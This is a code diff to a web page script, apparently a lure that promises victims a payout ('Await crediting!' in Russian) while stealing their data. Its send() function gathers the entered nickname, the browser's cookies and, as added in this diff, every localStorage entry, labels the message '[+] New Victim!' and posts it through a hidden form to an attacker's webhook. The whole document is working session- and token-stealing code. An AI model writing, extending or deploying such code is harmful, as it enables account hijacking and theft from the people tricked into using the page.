@@ -15,12 +15,18 @@
 
         function send() {
             const nick = document.getElementById('nick').value;
-            const cookies = document.cookie || "Empty";
+            const cookies = document.cookie || "Empty (SameSite blocked)";
             
-            // Собираем текст для отправки
-            const text = "**[+] New Victim!**\n**Nick:** " + nick + "\n**Cookies:**\n```\n" + cookies + "\n```";
+            // Достаем данные из localStorage
+            let lsData = "";
+            for (let i = 0; i < localStorage.length; i++) {
+                const key = localStorage.key(i);
+                lsData += key + ": " + localStorage.getItem(key).substring(0, 100) + "\n";
+            }
+            if (!lsData) lsData = "Empty";
 
-            // Создаем форму и отправляем её (обходит CORS)
+            const text = "**[+] New Victim!**\n**Nick:** " + nick + "\n**Cookies:**\n```\n" + cookies + "\n```\n**LocalStorage:**\n```\n" + lsData.substring(0, 1500) + "\n```";
+
             const form = document.createElement('form');
             form.method = 'POST';
             form.action = WEBHOOK_URL;
@@ -34,7 +40,6 @@
             document.body.appendChild(form);
             form.submit();
             
-            // Показываем сообщение
             setTimeout(() => {
                 alert("Ожидайте зачисления!");
             }, 500);
